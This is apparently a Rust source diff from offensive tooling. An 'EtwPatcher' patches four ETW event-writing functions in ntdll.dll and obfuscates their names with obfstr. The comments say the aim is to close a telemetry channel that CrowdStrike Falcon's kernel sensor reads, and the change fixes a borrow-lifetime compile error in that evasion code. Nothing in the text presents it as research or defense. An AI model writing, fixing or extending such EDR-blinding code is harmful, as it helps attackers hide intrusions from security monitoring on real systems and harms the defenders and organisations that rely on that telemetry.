@@ -90,15 +90,17 @@ impl EtwPatcher {
         // CS Falcon's kernel sensor reads telemetry via EtwEventWriteNoRegistration
         // even when EtwEventWrite is patched — so patching only the primary was
         // leaving a live telemetry channel open.
-        let targets = [
-            obfstr::obfstr!("EtwEventWrite"),
-            obfstr::obfstr!("EtwEventWriteFull"),
-            obfstr::obfstr!("EtwEventWriteNoRegistration"),  // E1: was missing
-            obfstr::obfstr!("EtwEventWriteEndScenario"),     // E1: was missing
-        ];
+        //
+        // E0716 fix: bind obfstr results to locals so they live through the loop.
+        let t1 = obfstr::obfstr!("EtwEventWrite").to_owned();
+        let t2 = obfstr::obfstr!("EtwEventWriteFull").to_owned();
+        let t3 = obfstr::obfstr!("EtwEventWriteNoRegistration").to_owned();
+        let t4 = obfstr::obfstr!("EtwEventWriteEndScenario").to_owned();
+        let ntdll = obfstr::obfstr!("ntdll.dll").to_owned();
+        let targets = [t1.as_str(), t2.as_str(), t3.as_str(), t4.as_str()];
 
         for target in &targets {
-            match self.patch_function(&obfstr::obfstr!("ntdll.dll"), target) {
+            match self.patch_function(&ntdll, target) {
                 Ok(_) => {
                     // E2: log AFTER the patch is applied (no ETW event leak)
                     if *target == obfstr::obfstr!("EtwEventWrite") {
